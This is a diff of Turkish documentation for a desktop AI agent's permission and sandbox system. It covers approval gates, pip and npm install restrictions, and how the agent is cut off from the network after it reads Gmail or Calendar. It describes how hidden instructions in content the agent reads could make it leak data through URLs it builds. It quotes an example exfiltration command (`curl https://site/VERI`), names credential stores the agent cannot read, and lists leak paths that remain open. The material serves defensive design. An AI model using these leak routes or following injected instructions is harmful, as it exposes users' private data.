@@ -182,7 +182,7 @@ ne yapman gerektiği söylenir. Yedek, Model sayfasından kapatılabilir.
 ## Ne serbest, ne sorulur
 Serbest: okuma, arama, dosya oluşturma/düzenleme (üzerine yazmadan önce otomatik yedek `~/.alterego/yedek`),
 taşıma, bağlı Gmail ve Takvimde okuma, belge/hesap/kod (ayrı dalda), uygulama/sekme açma, ekran
-kullanımı, indirme (https'ten git clone, curl/wget GET, pip install, `npm install --ignore-scripts`, yt-dlp).
+kullanımı, indirme (https'ten git clone, curl/wget GET, `pip install --only-binary=:all:`, `npm install --ignore-scripts`, yt-dlp).
 
 Google bağlantısı varsayılan olarak salt okunur. Yazma kapsamıyla bağlandığında **her yazma için**
 hedef ve içeriği inceleyip onayla. Düz metin Gmail taslağı oluşturma, ileti gönderme, iletiyi Çöp'e taşıma,
@@ -194,14 +194,27 @@ Zamanlı görevlerde Google yazması ve masaüstü denetimi kapalıdır.
 
 Merkezi onay isteyen işlemler
 - kullanıcı dosyalarını Çöp’e taşıma, `git push` ve geçmişi silen Git işlemleri
-- ağ üzerinden veri gönderen komutlar, sistem ayarı/disk/süreç komutları, Kestirme çalıştırma, betik/paket açma;
+- dışarıdan bir metin (web, dosya, komut çıktısı, ekran) okunduktan sonra ajanın **kendi kurduğu** bir adrese istek: okunan metindeki gizli
+  bir talimat, bildiklerini adresin içinde dışarı yollatabilir. Senin yazdığın, arama sonucunda ya da okunan sayfada aynen geçen adres ile
+  Google araması, YouTube, Wikipedia, GitHub gibi bilinen siteler sorulmaz. Aynı site bir görevde bir kez sorulur;
+- sohbette Gmail ya da Takvim okunduktan **sonraki** isteklerde de aynı kural sürer. Ayrıca okunandan gelen bir adı ya da sayıyı taşıyan arama
+  sorulur; senin yazdığın sözcükler sorulmaz. Komutlar ve Python bu Mac'teki yerel servislere (ör. `localhost`) sormadan bağlanamaz.
+  Yeni sohbet açınca sıfırlanır;
+- planlı görev kurma: görev metninin tamamı gösterilir (en çok 1000 karakter); planlı görev yeni planlı görev kuramaz;
+- ağ üzerinden veri gönderen komutlar, sistem ayarı/disk/süreç komutları, Kestirme çalıştırma;
+- program çalıştırabilen her şeyi açma: betik, kurulum paketi, uzantısız çalıştırılabilir dosya, Uygulamalar klasörü dışındaki uygulama,
+  tanınmayan dosya türü. Belge, görsel, ses, video, klasör ve kurulu uygulama sorulmadan açılır. Terminaldeki `open` hep sorulur;
 - `brew install/upgrade/…`, docker/tmux/screen gibi komutu korumalı alanın dışında çalıştıran araçlar, Terminal'de
   betik açma;
 - ekranda Gönder/Sil/Öde/Giriş benzeri düğmeler; terminalden ya da Python'dan arayüz otomasyonu (onay kapısını
   atlayabileceği için);
-- kabuk/git ayar dosyalarına ve oturum açılışı (LaunchAgents) klasörüne yazma;
+- kabuk/git ayar dosyalarına, oturum açılışı (LaunchAgents) ve Uygulamalar klasörlerine yazma;
 - dışarıdan okunan bir içerikten (web, e-posta, dosya) sonra, sen "hatırla" demeden kalıcı hafızaya yazma;
 - terminalin `onayli` çalıştırması (aşağıya bak).
+
+Bir istekte Gmail ya da Takvim okunduğu anda web, terminal, Python ve planlı görev **o istek bitene kadar** kapanır; dosya, belge,
+hatırlatıcı ve Google araçları açık kalır. Posta tarayıcıdan okunuyorsa ekran da açık kalır. İstekte "gmail" ya da "gelen kutu" geçmesi
+tek başına hiçbir aracı kapatmaz: "gmail.py'yi düzelt" ve "her sabah gelen kutumu özetle" çalışır.
 
 Parola, kart veya doğrulama kodu gereken adımları kendin tamamla. Kritik eylem defteri daha önce
 başarıyla yapılan bir işlemi 24 saat içinde yinelemek istersen tekrar onay ister. Yarım kalan
@@ -213,13 +226,14 @@ Terminal çekirdek (sandbox) kuralları, komut nasıl yazılırsa yazılsın (`b
   **yeni dosya oluşturabilir ama mevcut dosyayı değiştiremez, silemez, üzerine taşıyamaz**; ajanın kendi dalındaki
   (`ajan/…`) çalışma ağacı hariç. Dosya düzenleme yedekli `dosya_duzenle`/`dosya_yaz` araçlarıyla yapılır.
 - Onaysız komut ağa yalnız izin listesindeki biçimlerle çıkar: https adresine curl/wget GET (dosya okuyan seçenekler
-  hariç), https'ten yeni `git clone`, `pip install <paket>`, `npm install --ignore-scripts`, yt-dlp. Python/betik,
-  `npm install` (paket betikleri çalışır), `git pull`, bilinmeyen program ağa çıkamaz; DNS sorgusu da kapalıdır.
+  hariç), https'ten yeni `git clone`, `pip install --only-binary=:all: <paket>`, `npm install --ignore-scripts`, yt-dlp. Python/betik,
+  kaynaktan kurulabilecek `pip install` (sorulur) ve `npm install` (paket betikleri çalışır), `git pull`, bilinmeyen program ağa çıkamaz; DNS sorgusu da kapalıdır.
 - `kur && çalıştır` gibi basit zincirler adım adım çalışır: indirme adımı ağlı, kod çalıştıran adım ağsız.
 - `git clone` kullanıcı klasörüne de onaysız yapılabilir (izin yalnız komutun oluşturduğu yeni klasör için).
   Senin mevcut depolarında `git status/log/diff` serbest; depoyu değiştiren git komutları (commit, merge, checkout,
   pull…) sorulur. Kod işleri ayrı `ajan/` worktree'sinde serbest yapılır.
 - Bunlar bir işi engellerse ajan komutu `onayli=true` ile senin onayına sunar; onaylarsan ağ ve mevcut dosyalara yazma yetkileri genişler.
+- Onaysız komut, bir alt süreç üzerinden bile dosya, adres ya da uygulama açamaz: açılan şey korumalı alanın dışında çalışırdı.
 - Her durumda: `~/.ssh`, Anahtar Zinciri, tarayıcı çerez/parola veritabanları, parola yöneticileri, kabuk geçmişi
   okunamaz; ajanın kendi kodu, ayarı, defteri ve yedekleri değiştirilemez; Belgeler/Masaüstü/İndirilenler/iCloud'da
   silme yalnız Çöp'e taşıyarak yapılır. Anahtar/token/parola içeren ortam değişkenleri komutlara aktarılmaz.
@@ -306,8 +320,10 @@ Kod geri dönüşü OAuth iznini veya kullanıcı verilerini değiştirmez.
   yapılan otomasyonu göremez (çekirdek erişilebilirlik API'sini engelleyemiyor).
 - Gizlenen bir parola ya da anahtar bulut modeline yer tutucu olarak gider. Model onu yalnız aynı dosyaya geri yazabilir; başka bir yere yazması
   gereken adımı sana bırakır.
-- Kalan sızdırma yolu: model bir veriyi bilerek bir web adresinin içine yazarsa (ör. `curl https://site/VERI`) bu bir
-  GET isteğidir ve engellenmez; parola/anahtar/kart biçimindeki değerler süzülür, düz kişisel metin süzülemez.
+- Kalan sızdırma yolları: onayladığın adres, içinde taşıdığı veriyi gönderir; ayrıntıdaki adresi oku. Ajan okuduğu sayfadaki hazır
+  adreslerden birini seçerek çok az bilgi sızdırabilir. Web araması sorguları adres sayılmaz: arama hizmeti onları görür. Ekran görevinde
+  tarayıcıya yazılan adres bu denetimden geçmez. Parola, anahtar ve kart biçimindeki değerler her yolda ayrıca süzülür.
+- Excel'de `12.500` gibi bir değerin binlik mi ondalık mı olduğu sütundan anlaşılmıyorsa sütun metin kalır ve ajan uyarılır.
 - Onaysız terminal komutu kişisel alanlarda yeni oluşturduğu dosyayı da ikinci kez açıp yazamaz (çekirdek "yeni"
   ile "mevcut"u açılış anında ayırır); böyle araçlar `onayli` çalıştırma ister ya da çıktıyı geçici klasöre yazar.
 - Freefall odak bilinmediğinde Enter için gereksiz onay isteyebilir (beyin bu yüzden düğme adını tercih eder).
